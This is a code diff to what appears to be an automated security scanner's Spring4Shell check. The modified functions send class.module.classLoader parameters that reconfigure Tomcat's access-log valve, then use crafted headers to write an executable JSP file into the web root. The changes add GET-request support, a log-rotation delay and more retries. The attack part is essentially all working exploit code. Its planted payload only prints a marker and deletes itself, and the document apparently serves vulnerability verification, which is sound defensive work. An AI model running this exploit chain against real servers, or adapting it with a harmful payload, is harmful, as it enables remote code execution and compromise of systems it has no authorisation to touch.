@@ -6211,9 +6211,17 @@ var nginx2root_detection_default = defineCheck(({ step }) => {
 const SPRING4SHELL_VALVE = "class.module.classLoader.resources.context.parent.pipeline.first.";
 function spring4ShellFormSpec(request, fields) {
   const spec = request.toSpec();
+  const encoded = new URLSearchParams(Object.entries(fields).map(([name, value]) => [SPRING4SHELL_VALVE + name, value])).toString();
+  if (/^(?:GET|HEAD)$/i.test(request.getMethod?.() ?? "")) {
+    spec.setMethod("GET");
+    const original = (request.getQuery?.() ?? "").replace(/^\?/, "");
+    spec.setQuery(original ? `${original}&${encoded}` : encoded);
+    spec.setBody("");
+    return spec;
+  }
   spec.setMethod("POST");
   spec.setHeader("Content-Type", "application/x-www-form-urlencoded");
-  spec.setBody(new URLSearchParams(Object.entries(fields).map(([name, value]) => [SPRING4SHELL_VALVE + name, value])).toString());
+  spec.setBody(encoded);
   return spec;
 }
 var spring4shell_jsp_proof_default = defineCheck(({ step }) => {
@@ -6237,14 +6245,20 @@ var spring4shell_jsp_proof_default = defineCheck(({ step }) => {
     if (preflight.response?.getCode() !== 404) return done({ state });
     let changed = false;
     try {
-      const pattern = `%{X-OffensIA-J4S-Open}i out.print("${marker}"); new java.io.File(application.getRealPath(request.getServletPath())).delete(); %{X-OffensIA-J4S-Close}i`;
+      const pattern = `%{X-OffensIA-S4S-Open}i out.print("${marker}"); new java.io.File(application.getRealPath(request.getServletPath())).delete(); %{X-OffensIA-S4S-Close}i`;
       changed = true;
-      await context.sdk.requests.send(spring4ShellFormSpec(source, {
+      const setup = spring4ShellFormSpec(source, {
         pattern, suffix: ".jsp", directory: "webapps/ROOT", prefix: filename.slice(0, -4), fileDateFormat: ""
-      }));
+      });
+      setup.setHeader("X-OffensIA-S4S-Open", "<%");
+      setup.setHeader("X-OffensIA-S4S-Close", "%>//");
+      await context.sdk.requests.send(setup);
+      // Tomcat checks access-log rotation at most once per second. Wait for
+      // the changed fileDateFormat to reopen the log at the JSP destination.
+      await new Promise((resolve) => setTimeout(resolve, 1200));
       const trigger = getSpec(source.getPath());
-      trigger.setHeader("X-OffensIA-J4S-Open", "<%");
-      trigger.setHeader("X-OffensIA-J4S-Close", "%>//");
+      trigger.setHeader("X-OffensIA-S4S-Open", "<%");
+      trigger.setHeader("X-OffensIA-S4S-Close", "%>//");
       await context.sdk.requests.send(trigger);
     } finally {
       if (changed) {
@@ -6255,7 +6269,7 @@ var spring4shell_jsp_proof_default = defineCheck(({ step }) => {
         }));
       }
     }
-    for (let attempt = 0; attempt < 2; attempt++) {
+    for (let attempt = 0; attempt < 5; attempt++) {
       if (attempt) await new Promise((resolve) => setTimeout(resolve, 1e3));
       const verified = await context.sdk.requests.send(getSpec(jspPath));
       const text = verified.response?.getBody?.()?.toText?.() ?? "";
